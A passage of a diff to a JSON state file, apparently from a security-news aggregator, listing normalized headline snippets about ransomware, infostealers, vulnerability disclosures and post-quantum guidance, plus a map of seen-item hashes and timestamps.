security issues industry experts span p p style direction ltr span style font size undefined join dan rik christiaan sabeen december 10 explore rapid7 s outlook 2027 consider year ahead could mean your security priorities span p p style direction ltr href lp rapid7 2027 cybersecurity predictions utm source blog utm medium webcast utm content webinar rapid7 2027 cybersecurity predictions utm term blog1 utm campaign global pla rapid7 2027 security predictions prospect eng target self span style font size undefined save your place webinar span span style font size undefined span p",
+      "ts": 1796484061.7127225
+    },
+    {
+      "norm": "uk tells public services stop paying ransomware racket critical infrastructure operators also face ban alongside mandatory attack reporting medium sized large businesses",
+      "ts": 1796484061.712725
+    },
+    {
+      "norm": "lunex stealer targets european hospitality firms fake google translate extension cybersecurity researchers disclosed details delivery chain been used deliver information stealer malware service maas platform known lunex attacks targeting hospitality sector europe instead bogus msi installer infostealer now arrives heavily obfuscated jscript file unpacks powershell stager small loader",
+      "ts": 1796484061.7127275
+    },
+    {
+      "norm": "foxconn confirms cyberattack extortion crew demands 15m apple supplier insists s business usual whitearmor claims swiped 55 gb sensitive data",
+      "ts": 1796484061.71273
+    },
+    {
+      "norm": "ransomware attacks hit record monthly high november comparitech recorded 1122 claimed ransomware attacks november 7 4 increase october n0n emerging most active group",
+      "ts": 1796484061.7127326
+    },
+    {
+      "norm": "hackers exploit mfa webinar reveals lessons 6 000 real world attacks having multi factor authentication mfa place doesn t mean your organization safe account takeover attackers using ai create phishing kits carry out voice phishing attacks trick users into giving up access their accounts these aren t necessarily techniques ai simply making them faster easier scale even organizations using phishing resistant mfa can",
+      "ts": 1796484061.7127352
+    },
+    {
+      "norm": "nsa urging rapid transition post quantum cryptography p nsa just published href release nsa advises immediate transition post quantum cryptography protect national security systems p blockquote p frontier si companies engaged u s government responsibly disclose recent discoveries impact security some cryptographic systems currently use this threat alongside existing concerns about quantum computing presents significant threat cryptographic systems protecting sensitive information nss critical infrastructure nearly every other facet modern technology depend cryptography secure communications trusted systems adversaries already collecting encrypted information decrypt once capabilities become available p blockquote",
+      "ts": 1796484061.7127383
+    },
+    {
+      "norm": "uk forced admit served apple secret decryption order p we all kind knew this but uk government been href admit p blockquote p up until today uk government s position essentially been would neither confirm nor deny whether issued apple href capability notice tcn these secret orders issued under section 253 href powers act 2016 which gives uk government powers require technology companies make changes their services facilitate exercise investigatory powers today href powers tribunal ruled uk government p blockquote",
+      "ts": 1796484061.712741
+    },
+    {
+      "norm": "patches take weeks here s do until then when vulnerability comes out most teams wait patch problem s usually still weeks away exposure starts long before then today waiting time matters more more because attackers increasingly breaking through vulnerabilities verizon s 2026 data breach investigations report found exploiting vulnerability now most common entry point",
+      "ts": 1796484061.7127428
+    },
+    {
+      "norm": "uk plans ransomware payment ban mandatory reporting firms public bodies cni face ransom payment ban while medium large firms must report attacks",
+      "ts": 1796484061.7127452
+    },
+    {
+      "norm": "countering ai ai reconstructing uat 10147 s observed operational attack chain talos reconstructed uat 10147 operation against vietnamese government server tracing actor s reconnaissance credential attacks attempts exploit web applications arcgis services",
+      "ts": 1796484061.7127476
+    },
+    {
+      "norm": "ai powered attacker bombards perplexity 48 000 requests just 13 minutes attacker targeted perplexity s infrastructure using cairn ai driven offensive tool",
+      "ts": 1796484061.7127504
+    },
+    {
+      "norm": "guy emailed passwords his wife who promptly lost them phishing attack company lost millions dollars",
+      "ts": 1796484061.712752
+    },
+    {
+      "norm": "uk government backs ofcom crackdown social media fraud ofcom set enforce rules fraudulent online advertising 2027",
+      "ts": 1796484061.712754
+    },
+    {
+      "norm": "critical vbulletin flaw gets public exploit unauthenticated remote code execution proof concept exploit now public critical flaw vbulletin allows anyone without account run operating system commands self hosted forum server flaw tracked cve 2026 137330 named vbulletin2shell fixed november 19 update security researcher duarte santos published his full analysis tuesday no confirmed attacks using flaw",
+      "ts": 1796484061.712756
+    },
+    {
+      "norm": "cyberattacks ghanaian banks spark fears ai swarms vague official statements unconfirmed reports plunged african country into confusion amid widespread attacks financial services firms",
+      "ts": 1796484061.7127583
+    },
+    {
+      "norm": "nsa calls immediate transition post quantum cryptography nsa urges national security system providers accelerate their pqc plans",
+      "ts": 1796484061.7127602
+    },
+    {
+      "norm": "autonomous ai hacker targets perplexity reportedly breaches two other companies artificial intelligence ai company perplexity disclosed infrastructure target unsuccessful attack conducted autonomous large language model llm driven agent late october early november 2026 aim harvest cloud ai service credentials attempting breach our systems malicious agent rotated through disposable accounts proxies",
+      "ts": 1796484061.712762
+    },
+    {
+      "norm": "nsa urges immediate post quantum migration after undisclosed ai cryptography discoveries u s national security agency yesterday told owners operators vendors national security systems nss accelerate their transition post quantum cryptography immediately frontier ai companies privately disclosed discoveries affect security some cryptographic systems use today agency said calling development significant threat",
+      "ts": 1796484061.7127638
+    },
+    {
+      "norm": "eagerbee phantomnet 2026 tracing links between backdoors hellonet campaign attacks russia phantomnet eagerbee shadowrelay modular backdoors connected each other hellonet campaign we break down architecture plugins previously undocumented loaders attack chains russia",
+      "ts": 1796484061.712766
+    },
+    {
+      "norm": "django4shell vulnerability enables django rce via geodjango form validation maintainers django released versions 6 1 4 6 0 11 5 2 20 address seven security vulnerabilities including critical security flaw could potentially enable remote code execution vulnerability tracked cve 2026 124827 cvss score 9 0 been codenamed django4shell mohamed k fathy head cybersecurity robusta technology group s incomplete fix",
+      "ts": 1796484061.7127678
     }
   ],
   "seen": {
     "00939d404edad11cb4a04cccec6762565cc98845": 1795996089.1093373,
     "00eb51171ea8a03ce2df67c28947199f8f7c7799": 1796376722.7005184,
     "015e86b1899a30bbdc83788b95f83adcf3978731": 1796431460.5181737,
-    "02f6355ad4351729891b73acd6b9333a24423c3b": 1795878806.407859,
     "04161675e605193e6ff63df81cf9b8a1e60e90bf": 1796431460.5181632,
     "04e7535e61e612e78ea250399339944f742d819c": 1795965378.8490727,
-    "0557f7261de71d6ca94c8d1de90ed82a8ffa8228": 1795878806.407872,
+    "05b2285dfdce93b4d76c12c9f0b6b859010fe655": 1796484061.7126849,
     "067d05994f709bb8d4aa218d2fa8d9da70685d0b": 1795965378.84906,
     "0715aeece2c5ea7745e65ba4a3c5e1e985844283": 1796064070.638768,
     "09be57be38cc6ef0df6167bbfc72c641daca307d": 1795965378.848994,
+    "09ee055036343232fa1380ea2d4cd81d6526ebb0": 1796484061.7126524,
     "0afff1bd7381c891be7894f37560f3e2c49ba8c9": 1795996089.109313,
     "0b9ffc93e9802d289cf39369b2c8c06316b4caa2": 1795965378.8490644,
     "0ba856e8574e74f064a6d12b95c6707557a93214": 1796279613.1205778,
@@ -1560,41 +1476,33 @@
     "12571e16d87e6ec31d23a5e8fad4e321e4f792ef": 1796431460.5182106,
     "1264dbf91ab382fa94c332d902b63975580f88fc": 1796279613.120669,
     "132069b85b8fd69723de65ffad33b2c60985ea10": 1795965378.8490825,
+    "1390fd428f673acaecb291f2abc023a3fc7994fa": 1796484054.6896725,
     "13f39e10910aca6525e41d1303e1b0a7de90bb07": 1796376722.7005615,
     "1572cfbc8e6865930f7ff344cc00dc3ece01ff00": 1795908436.0862885,
     "159ce0fc46d88fb59ff6da2c81fdb3bc56532faa": 1796064070.6387448,
     "15d8931249241012cd4db75027f84225f923bc8f": 1795996089.1094675,
     "163b6c2cf9aabd41112e9eb62937d5ebc4588fc7": 1795996089.109514,
-    "16c64913506b4d36668489f550bb87015ae61399": 1795828481.7509735,
-    "16f17e0f718480e7d3328f05399de3da4fce6e90": 1795878806.4077792,
-    "170cd467c630bfa77ba05953b8a786a7c597be35": 1795828486.4785223,
-    "1838248a60d9044040f647fbae585a096108889a": 1795828486.478541,
     "18bf141d2661557ca190612f030aeca98ea90a13": 1795908436.0862932,
-    "1b6528cb525ca35ccfe4c6de278bdda1b74f925a": 1795878806.4078288,
     "1b9a8a65371896be23f074ed303d9c6f5511e71b": 1796175323.0940018,
     "1c7c6dd2f39fa172476a890f3c7ab98cdf630386": 1796279613.120709,
-    "1d4b67e404ea5230e0df44c12e73e8f97f6140b3": 1795828486.478505,
     "1d721fa902295cc1323e6b897f6a88f97bec8dd8": 1795965378.8489847,
     "1d8e19e4666eaa514cef90bb5fa7fb85685cbce4": 1796431460.5181596,
+    "1dc62c04ec52749a85a38ba721ec168183f1503d": 1796484061.7127452,
     "1e6bab83f990ca0ced7c5437eba404dff98b1302": 1796376722.7004952,
-    "1f8f175397bff05317092523c892fdde31c28a1a": 1795878806.4078228,
     "22c6ef693aeebfce960b14687d6e683965a8a918": 1795996089.109429,
     "233ec4004daf4cede73908b93fadaa5851cc0c80": 1795996089.1094496,
-    "235c91400cfbaf46a7a35f37019f6ad6387ff483": 1795878806.4077833,
     "23bfdd1f01f90530827f601e25f38ed14e3ea5e7": 1796431460.5181367,
     "24755a352d3db0870291b01911ace38663240799": 1795965378.8490143,
     "248ec7d99c83bdb0c901937a64752ab40014dfd0": 1796064070.6387382,
     "250a0b74db7d26da7e35d8832c74a3cf35757d6e": 1795908436.0863037,
-    "253aae07f4b890d130bc6ef863c4dd3181e3f166": 1795878806.4078429,
     "254471629b87bdd005f26280f8b30f1a0b3774d5": 1796431460.5181894,
     "2551ca6d0cd617ec58876b65261a5448af110224": 1796279613.1206725,
     "259243c742ec04c69f1278cd6e81d64241dcaf1d": 1795908436.0861826,
     "2607e0272e790e8e2781a539b633aa8571a58043": 1795908436.0862024,
     "26752a98fd125cb4bcc6201aff7b40fe398eebfd": 1796175323.0941627,
+    "2718ac42750b97cadc9276872c93422e959c324c": 1796484061.7127602,
     "2735ba7149f5684227923a9ce6a8923b09d81d46": 1795965378.8490665,
-    "273c692ec6e6b04d20171f7a5dfd62ba812ccb64": 1795828486.47851,
     "27b4ee16aef662444d519ed9053b66df11e55431": 1795908436.0862188,
-    "2810027585c5f3b558764b60c6a3d31c978637c2": 1795878806.4078326,
     "285e5e3adefd95da7e27ff2731d0a0708e78a194": 1795908436.086276,
     "29d3645f74b2fb62019c008fd15a049e20450764": 1795908436.0863166,
     "2a386822f895a29d8cd42b6d11d202d50600c228": 1796376722.7005975,
@@ -1605,47 +1513,46 @@
     "2bfe74fb19d503b2e2d166ffb72fee2a9dbc78cb": 1796431460.51822,
     "2c3a16c81fa1a351b907fa90c6eddb13774a7c75": 1795908436.0863013,
     "2c4db8477b3222d5a1c6ab0e6f18739884ea1ce3": 1796064070.6387417,
+    "2ce1bfce29ede572db8932fc5fed85dca2aa335f": 1796484061.712661,
+    "2e80ec5e578236f9a45d3155d39839fd6caa62ad": 1796484061.7127037,
     "2f52955775c1bf95ac04f20864e0ad96a12b5a97": 1795908436.0862453,
     "30a100876d15bca4e203f311441967bb60f5699d": 1796279613.1206124,
-    "31063f2ef695ea4e325c501d7bc1a2a14e6c92ba": 1795878806.4077907,
     "32d471e9df6b1166c865bd8a215e9b3851fe44a8": 1796376722.7005653,
-    "35aed7f27fbb0710a0b6e764ce2aa825cc104949": 1795828486.4785192,
-    "35e5f1497c5f1f3fa49e22f83190a2a931cfb682": 1795878806.4078395,
     "3630b576233fce33c409a9e4690fc53a974f8e31": 1796376722.700569,
     "364b978cc5a3b5721dbefb0d77bc9eca7b13cd3a": 1796376722.7005,
     "36ca70b15eec0f2f0b6157c281131ded2fc96ef8": 1796064070.6387172,
     "37c0e3e1926b305e1a0576eb03ab4118406f6e94": 1795965378.8490853,
+    "384b94efe2a984509ef65848335dec8149f242a5": 1796484061.7127383,
     "39c89a7b3e32d2cf612db3d9bc49c8906078d390": 1796376722.7005327,
     "39f07fa6d531f4e0d677190ca2a7fc9916e2aa0d": 1795908436.0862312,
     "39fdf0945f5febab2eea89071eeb50933b27a30c": 1795908436.086242,
+    "3a40f2d15c4d6348a65983e71b3cf3636b722a68": 1796484061.712631,
     "3a7b569916d745088cd980262bd427d2a8e7886f": 1795908436.0862975,
     "3aae7f73c26836d715b1d2b3fcc163208fd8fa65": 1796376722.7004855,
-    "3b6a51103bfae25be68d30f23111518e435ce9ed": 1795878806.4078083,
     "3b8939cd6e35c1ec377db330038c1bc291ca7eb2": 1795996089.109353,
     "3bcfe28890c2f531a9ce83c084f21f43a16e83fa": 1796175323.094144,
-    "3c3eab5ceb3d840cde407e2b8e8121a1d4565916": 1795828486.4785318,
     "3d04164c61d01ae62a8553b31345b790f28545a6": 1796431460.5181813,
     "3e6f4335ce749d6c237aa4c8e42c360b84b4f664": 1795996089.109663,
     "3ed3a3d15d3e9c82e7b0d93108da4ae7d1418017": 1795965378.8490765,
     "4057ced6d5b2467393aad90e35258ca56a5322f6": 1795965378.8490696,
-    "4088b82c9d863903fb40a4711199016ed18337a0": 1795878806.4077747,
     "43aaadeab2e03e4ff1608a8b78212b277b4daa35": 1795908436.0863059,
     "4400201e3866f7fb5783368136d99534f990b031": 1795908436.0862522,
     "441d9def7ea5ce0ac6c11b386529f697ff0f75eb": 1796376722.7005234,
+    "443d24a5841debfcf4d869092bdd64d902764011": 1796484061.7127638,
     "4458a1356a35b744a453b294fa6f7cb5b1d98275": 1796175323.0940995,
-    "453a571c3295ab4cc781fa4c1a142b5055249570": 1795828486.4785447,
     "45b0dd984ab14c1cfd132b84b95b84d78b8a4e17": 1796175323.0940862,
     "466eabbfb019094d445216535a61165e03628a4a": 1796431460.5180843,
     "471ea8bf94e66bbd6c9c8820b9baf983a9f0e45f": 1795965378.849043,
     "4939d779215ebe123ffe4167ccb0b9ab5d9834e6": 1796175323.0940573,
-    "49bf8b366c47018c1d1bdf4296ebe734f0161304": 1795878806.407787,
     "4a54a59f33d9b76899aced02e74bc422cb9d5f57": 1796175323.0941603,
     "4b3aec135898504e840da00eeeb4b39a5bc66221": 1796431460.5181222,
     "4cb02bd8a6c62d99066577301c301bde1435f276": 1795996089.1095808,
     "4de0291cd7ca7ce3d67f4cba285c632dc6ad4ed4": 1796064070.6387658,
+    "4e086d369e40388ee8b4c09506e5c910b623ab99": 1796484061.7126935,
     "4eda8a69789bd7de99fbe55b3abc668ca124b44c": 1795965378.8490045,
     "4edbe985a48969b71d82955f18d6e1076ad74fdc": 1796175323.0941038,
     "4edf83fff5e5c78cc699fb2ce310b17bdcae4310": 1796431460.5181334,
+    "4eefd27f1967b1e26bd4e80cc2a07679ce6a9079": 1796484061.7127678,
     "4f678ae197795f077ce3bb070ece653b2a9be521": 1795996089.109394,
     "4faa48c4d2141f7b0d0f386fe6b08fbb421a7b8e": 1795908436.086228,
     "5059ec0f3c16021c61e241c7de92d8d2f280b3cb": 1796064070.638747,
@@ -1659,8 +1566,8 @@
     "56700f399dd97d1fb8e58efd09a746f99b929316": 1795996089.109528,
     "57a9850fb89b46f6bb63a23029af2bbdab217a90": 1796279613.120661,
     "57d7ee05b83fd99b83a2b542f9deff0faf7ff559": 1795996089.1094344,
+    "57e63991ab088e0278b199b469795efc71340783": 1796484061.7126973,
     "585001b1978a5c70adf9fbc807efee8d407400fc": 1795996089.109637,
-    "59d2b6c637bd386983d3b94ed46c4dd1a6f639e3": 1795878806.4078548,
     "5b3aeaed159198441c086289332cef23af313bdc": 1796175323.09407,
     "5be14df72cefaec084b390b06d38baa6a84ee51e": 1795908436.086216,
     "5c32c385d42843f9adabdbcc65b2be8de49d04e0": 1796279613.1207035,
@@ -1671,23 +1578,22 @@
     "60e1c15d254672036552357a98d883897f8740c5": 1796279613.1206033,
     "6107bed1cb4b6bcff9e4f17421cfb4e3fb84e476": 1796376722.7005458,
     "61209818faef07ea6e793b7ac04dc4dfbcc55276": 1796175323.0941465,
-    "628a6d7c0f13861d1477647e5478bc7093c3b38a": 1795878806.4078639,
+    "615036abdf2c70e102d4371702763bdbb4877f06": 1796484061.7126648,
     "63b84b48fd3c5f6c48ee30c27d7d54e9dd86da2c": 1795908436.0862222,
     "63d6d101ab6d43606bbab6e3a5eb767d75134938": 1795908436.0862906,
-    "662466985d9efc929e758ac381203d7f3704b1c5": 1795878806.4078119,
     "67114ad22bf7c88cb55fe0bb18ad732accfa685f": 1795996089.1095624,
     "6723a0685732526685fa76079525c19a7dad09ff": 1796064070.6387632,
     "67b632145e3e6801b1fb404cac4e5817e2d010b5": 1796279613.120685,
     "67fd707758cd174c255ac005f702f67285f098ed": 1796279613.120706,
     "682371bfbe60c49426922f808c89b48271c976bb": 1795908436.0862381,
-    "688d34085c16818f44f54f4fcb2ced49ab68f449": 1795828486.4785123,
     "696ee508e20b6acef3f2a9bd16b256f101de4ff3": 1795908436.086259,
     "6ac03b793036b6e7c6d347382b3800ddd690e1d7": 1796279613.1206307,
     "6b07480ef2f13f43ee64b104f6436617370a2a29": 1796431460.5182145,
+    "6e430d660a7a7bd7a2fc72e3ebb30e735554e466": 1796484061.712689,
     "70746d6279dbb67e6df6964c6904bbe70a45e046": 1795965378.8490074,
     "716b629ae1cd79d0f096404e2a9938fc642ee3bf": 1796279613.1207113,
     "72366b3fa03c2c2b39e0104786af43490f672682": 1796175323.0941083,
-    "72cf1a5347d22a6298f4f8f7e969795e732d4dc4": 1795828486.4784923,
+    "7314e865e7f2cbe8f43cde3133bec384cfc2a12f": 1796484061.712756,
     "741f2fcbf5c6852bde5ff23ad882b7dc169d3af7": 1796376722.7005916,
     "74203c763715972eabb3ca7130e6cc832a129aec": 1796279613.1205883,
     "7505260436ac52847e597f8c1f222e8353c93323": 1796279613.120626,
@@ -1704,31 +1610,31 @@
     "79e897c47e9dbb7f2389b63cd0849329f8036a3c": 1795965378.8490796,
     "7a1027e259c912e34964a89b19e0b87b4df05e46": 1796064070.6387217,
     "7acaf8edf1f7a74444e171cc5b586b6020792263": 1796431460.5181153,
+    "7af80f27f51e582877b02697ace4b0f0dc113e3b": 1796484061.7126815,
     "7c0dc986abc40285a783dd609d62bc4ad340aba5": 1796431460.5181403,
     "7d080f99d57f69e096e5cf6f4ce8a3888cafc0f3": 1796064070.6388009,
     "7d247f4a25f946e37300ebfe4621fc37aaeea3c0": 1796431460.5180936,
     "7eecf551fade765e01cf73aae99f32029f860a13": 1795965372.952541,
     "7fd544ad9b708b44e3c57ec263e15d50a1e0bfb1": 1796175323.094066,
     "7ff5ebdf54049fd1f5d5e7fa998ca6f9adcd0506": 1795908436.0862796,
-    "80364be63be75b7d462c22521767fceb862da6c5": 1795878806.4078617,
     "816f6eeeda5b4d5c1ea32ac9741fc7eb73d22370": 1795996089.1096926,
     "82627ad424902f8a418092d1e5d7be4912ef7677": 1795965378.8490167,
     "82a2c6db012cbbd849ae2ca44a8d2b4fd7abf212": 1796431460.5182168,
-    "82b76084c3aaddba0be3cf30ffb44c2f0c9468ae": 1795828486.478517,
+    "82c6ef593651a6016f692a3ed95576c868a19d94": 1796484061.7127476,
+    "83a90eff1cbad6b0284e3ff82b3699db7f57b0a2": 1796484061.7127156,
     "83d130e7ba9f7dd16780b5aa051506c65599588d": 1795996089.1094174,
     "843f0669e299ae9eff18305452439ad13fe5651e": 1795965378.848981,
     "8447ac01055b9cd819a0a9d9601c0dc0fdc09419": 1796064070.6387973,
     "844ef1675138df215552ff374ca42c86815f754d": 1796376722.7005584,
     "852a324e96efe69b3d7fc994b778d4d4f1bcb0a5": 1796064070.6387248,
     "853187f21bfe073e515d751e87fbc376737c7692": 1796376722.7005103,
-    "862c3998dd63db20fc587cc4bab2e79caf66eb79": 1795828486.4785361,
+    "85687e72b8a432eacac12d14b9cacbf6d52903d8": 1796484061.712766,
     "888ac6df2541e040f6850424b735d007a1d325df": 1796175323.0940785,
     "8a658780d3dc38b36afb1d77808a1108ec359c01": 1796064070.6387913,
     "8a8baed46bfa9103fac1fa3e320651b541d792c5": 1796279613.1206074,
-    "8b62149719af4472f4a087a556d7f7b40188d309": 1795828486.4784946,
+    "8aaf2daa0cbaf3420e6ac5c53d6efd5c11a0b621": 1796484061.712754,
     "8ba2d9ec8f472eba11f53579ab3243b3da26171d": 1796064070.6387317,
     "8bd7b2454b82103019a207fe2d0d237b2d0ee3fa": 1796431460.51813,
-    "8c3b50d164d98c781c40f207a1cf560dec425d1d": 1795878806.407794,
     "8c7df99845ca3be937c09e8af1c992192ce946d7": 1796431460.518119,
     "8ca8ad8d111336029b057b5595afc806cacd873f": 1795965378.8489773,
     "8cc5ccfba0addfc92f2cd97ac599b2973d93fb4c": 1795996089.1093829,
@@ -1741,15 +1647,13 @@
     "90ac76e5f96e3e84dc3ec47c1c87a5b8e3449ddb": 1796279613.1206903,
     "9120781a14c58da1587a01fe18010dfc48cbf840": 1796064070.6387494,
     "914614ea47461908b4a841a861ffdcb01d5484eb": 1795965378.8489878,
+    "91ce0a264489b2ee7a630ed12eb6a50abdb6088c": 1796484061.7127275,
     "924e41f241bd22b9012fe6e10afe15bf11dc6531": 1796376722.7004976,
-    "93138fbb4db250e2f971440df834d5bcb0c62785": 1795878806.4077659,
-    "9327bd5edc1203684233a98db4101deb0ce7b189": 1795878806.4078043,
+    "9472d10c195f1fb62c2b2abc8ddfa33c58d59795": 1796484061.712725,
     "9500df075a9b45c20ed054106945e659fd708de8": 1795908436.0862625,
     "9527c27fd7eccdf2ff0f6d715e0bed0a4f83f192": 1796279613.1206753,
     "9540e50fd11062048f2dd63c4f4e6754844f049d": 1796064070.6387517,
     "958f70a8eb98c649d64a72dc545aa70542e9600c": 1796376722.700583,
-    "95e1986b820d2a3404c1e1596549fd8d6659dd46": 1795828486.4785147,
-    "967a6a914dcf3b177071647af43573947c7fd18b": 1795878806.4078007,
     "973258931ec565e9ac62456910a3e8a4a175672f": 1796431460.5181704,
     "979b01f6c50a4258cbac6fd7568463336a0ed883": 1796064070.6387143,
     "97af748c920c757d93267b44d1a074e0326465cb": 1796064070.6387353,
@@ -1757,19 +1661,16 @@
     "9961abc5c67f2804998390c7f69c0246e5985513": 1795996089.10959,
     "999ceca9b1cf268ba9bd51e5b1940a001840c38a": 1795996089.109454,
     "99e7d99b0dd331dc2a529085f7dcb606f443f3c0": 1795908436.086235,
-    "9a5641a98b228a3125f95d9a279ca0813f5d074a": 1795828486.478473,
     "9a86af6e8c2fabbffa56e92e066b857378cef2f9": 1795996089.1096697,
-    "9ad18cf8e21e4bbb8cb1d87af789a69a68131b46": 1795828486.4785585,
-    "9b2dca1639f78a8aa66d231c4d5e5f6434d3f27d": 1795828486.4785,
     "9b7a0cbc311dee811f3caed8e923b009f4e82509": 1795996089.109545,
+    "9b96157153da3bcc4a3831ebcf106007fac4703b": 1796484061.7127116,
     "9c6ad30951f8f939b0940d402767cfccbaeefe1b": 1796279613.120541,
     "9f03b9c501b63676eb87bac46d9306e44efb18b0": 1795908436.0862496,
     "9f3bdc952b6d3bd301cfafb982a0cb9c99b28832": 1796431460.5181525,
     "9f890f5790486a0895094ab07053493d6a70dea3": 1796376722.7005484,
-    "9fc65d67c866b6acd6b3a108c24f9d23649b1bb4": 1795878806.4078658,
-    "a1419924eb78745cb5c24942a9e9787611d62f20": 1795878806.4078572,
     "a16a22d0776552f002817b79a0d63c3bfe15cf60": 1796431460.5181484,
     "a186e1bc7bb48715c4ec7ec57e199302d40308bb": 1796431460.5180972,
+    "a1ce6eda0fee6ace3170622e254c74f78cbacb1b": 1796484061.7126744,
     "a235d02d46e2e2aa45d21ebcf4aa483040105e42": 1795965378.8490496,
     "a2bf04cb1348a148056fb4f8f5b18372b052e20a": 1796431460.5181854,
     "a343d4849828a53b78ccd472a64fd4ac7281a5d7": 1796376722.7005804,
@@ -1777,19 +1678,18 @@
     "a442a697928faf5d77669465bd431ffe378fadd4": 1796279613.1206212,
     "a496ac4bfbd02c26970c7579e42dea5fe17e626e": 1796279613.1206517,
     "a6e8cbd7c6ce9b77ff2dd66a3ee14df1b3a7bd80": 1796376722.700586,
-    "a731319ae302ffd3ffffa01ec066e4adfb6e1621": 1795828486.4785547,
     "a877d9e96dc90632a7e672e9b952089c7269f592": 1795996089.109521,
     "a87887de0fe6255868457ae68ba36b01460650af": 1795996089.109626,
     "a884b4e4362a3b78e1d457a9c854107e79f95b85": 1796064070.63877,
     "a8b43473e1f275bb32c3eaf88305ca4176ee372b": 1796175323.0941548,
-    "a9aa37ceddf16814c33589d65029bbf5bd1bb0b3": 1795828486.4785075,
-    "a9c6a0863b5f39e8291ee2f4e6479c3c87885dbb": 1795878806.4077966,
     "a9fd8af64558c12fc2e4251ec6eb4f70c6e6868c": 1795965378.84904,
     "ab14d9714c7179848e110e20be29e7cab431fe35": 1796376722.7005122,
     "ab8d628f7d0e613ebc0a0c5c92acdaef1a8a2006": 1795965378.8490462,
     "ac95da57db285714150b641d089a1ac7e69f858f": 1796376722.7005074,
+    "ad4268a66b6ac9d39e9bf5969f33be8c378cb995": 1796484061.71273,
     "ae177087e50378cf600739ac630fc0dbce56a68d": 1796175323.0940619,
     "af019f17e205a1c0df9bb4ecda1dae31dec52b15": 1795908436.0862832,
+    "af05e056071f6cb9a976cba7871ba77881fd80f2": 1796484061.712741,
     "af157714ac71e6ee57728677fbbaa53107a1e3d1": 1795965378.848991,
     "af273c212a7740279a3a32ea712c700c2951d466": 1796376722.700555,
     "b01b1ea281284cc621c245e5a0ccf12235ce59f5": 1795996089.1094904,
@@ -1801,6 +1701,7 @@
     "b28a7578eae029d34fa8c5fe7fbfb548a5c96170": 1796064070.638756,
     "b3373dbf23b1cabe4f99184200e68b3774b96b3e": 1796175323.0941179,
     "b4b4304da4422384e266394e8c3de0bd9f2724f7": 1796064070.6387117,
+    "b504084c2aeb5af3af5659b5cf850a1f28f8ff1d": 1796484061.712762,
     "b5722418d9196b1dfcc416f6bd55ed525ae7394f": 1796064070.638761,
     "b577802c68fd64b5428b8659131d3d447b046d06": 1795996089.109573,
     "b66418eba9c48f7d033398e7a482dbd2999c6a7f": 1796175323.094074,
@@ -1812,7 +1713,6 @@
     "b892b9f7a4b76dc037e3fae8a7d341e5c52c957a": 1795965378.8490224,
     "b9185c6623af1243103b3a993feef15b7935963a": 1796064070.6387851,
     "b9a0c6b61ce8113575a4ab07082e48b5b14d7d88": 1796431460.5181072,
-    "b9da9e97a20605cdab6c480e7c6ec597acf88437": 1795878806.407848,
     "bad1ff8f8e4f5561bdccbfece35cdac0d59e9367": 1796431460.51809,
     "bc50902c68c93efe5d5fd5f669ecce257e2efbe2": 1796175323.0941575,
     "bc8757e404d2053e9f2b8620106dca9b822a6691": 1796376722.700595,
@@ -1820,12 +1720,12 @@
     "be34730964e6aa0b4be81a1f3842a6d4221bbf99": 1796279613.1207006,
     "be3ee2adc242329a876163b8777bc76a1e098a59": 1796279613.1206985,
     "bea59d177fac977faa6c7a1357d83ab957f0048b": 1795908436.0862997,
+    "bf5b1116b5d1b399016486d9d5898222b552f621": 1796484061.7126718,
     "bfc8b50758ad7c2662378907e2ab3040333ac2de": 1796376722.7005746,
     "bff2e56745526ee1b421a828c3bd31117a2dfce3": 1796175323.0941389,
     "c030311d199a580377bdc83cc27f772e96e42de0": 1795965378.8490577,
     "c2da0661d962c5821e9dbc6ab0d0aa001cc68ea5": 1796279613.12068,
     "c304995626e0527410130ace92691b8d076a49e0": 1796376722.7005265,
-    "c33ac200edb1beb10e6a7b4724c7c44483a55b63": 1795828486.4784894,
     "c4a071a7daa265b63b8e6d4e20058bb98c987d7c": 1796175323.0941412,
     "c54ea2e1916fd0aa3f13ca41aca0d4bcf6b05744": 1795996089.1096847,
     "c6c1a2cfdffd0836556f9522416b35191c9efa80": 1796064070.6387587,
@@ -1843,56 +1743,50 @@
     "cb8d7c0fa36772afd0b83af001e68a5b45eaf311": 1795996089.109409,
     "cbac746d95f97a530b20656252bd7485e4e05f32": 1796064070.6387746,
     "cc0f1f97276ebdca3430b91a69181521e4951adb": 1795908436.0862694,
-    "cca2595a4842309021f45cd1622694cd9071760d": 1795828486.4785514,
     "ccbeed83a0ad6138ac0ae4e1438c1ddd6068cf38": 1796431460.518203,
     "cd4d25c27a801ea8db0953bfa0e87e2e15bb7300": 1795908436.0862114,
     "cd9801a52dabaa4b87d649f7bcd91a7ec5d65664": 1796279613.1206164,
-    "ce2362fa272a2dc24fb12c5c84b77e345a05a3dc": 1795828486.4785616,
+    "ce0c4fb6008b8270a5aa3d89feffea28e5b33a76": 1796484061.7127428,
     "ce48c7fb264138d8526b6009cee06bae56ced506": 1795965378.8490198,
-    "ceba7551bef304a7a0e28a70f5711cf19db73799": 1795828486.4785478,
-    "d20cb913632d0a35f0e5d077baa71ad3b191ead5": 1795828481.4072154,
+    "d0d849fc057678c9e7f041accf3fcdc4d056041a": 1796484061.7127504,
     "d2fa6f8b0d0492be90aaf377ba299666ebf61e03": 1795996089.1095388,
     "d3028c21fa9237701430fd3617006a6eeca6a372": 1796064070.6387057,
     "d341a5302e6ec2c48868347dcf000443122cf4ff": 1796431454.2386816,
     "d4928ad1f97d3afaed7f3a7f81693208a0acfe9f": 1795908436.0862954,
+    "d4d78b40951e2af825604860b04b96b28f7e94c9": 1796484061.7126687,
     "d4db2aefae0632f5227e2eb7b7c19dab2640ddd9": 1795996089.1095521,
     "d58007794ae03805fe1c198b3a7096c6699dfed5": 1796431460.5181773,
     "d5b6592f6215bbb0d8dae82a2c81529ebba46263": 1796431460.5181105,
     "d5c84e81656fb962c8f1de9244b94456064028e4": 1795908436.086308,
     "d5ce378b68b4fc319be47e7115bc04950d907043": 1795996089.109345,
-    "d6540924f307e1884305eb8e5c4007373e1acd64": 1795878806.4078526,
     "d78a3913ffa9239a7992efa8db12492c3a7bcc7f": 1796376722.7004893,
     "d8346a01fb6e259fd6028316ac6ad927117bbddb": 1795908436.086225,
     "d872f2acc57e13534cc255df1d90e98ca1a2faac": 1796279613.1205933,
     "d8ca24b0685ee77740fab75279d7a9f757170c3c": 1796431460.518193,
     "d8fdc080c2df91a1f096fe446eb6de8069a1fd70": 1796175323.0940948,
-    "d903612ff256e76603be29b7fa385bf3a2285801": 1795878806.4078503,
     "d90d73473f8a4743c822e4c416c48a64677aa873": 1796376722.7005022,
     "d9ac136d5ea3fc1ed85c914c0713a3204cb7bc9e": 1795965378.849088,
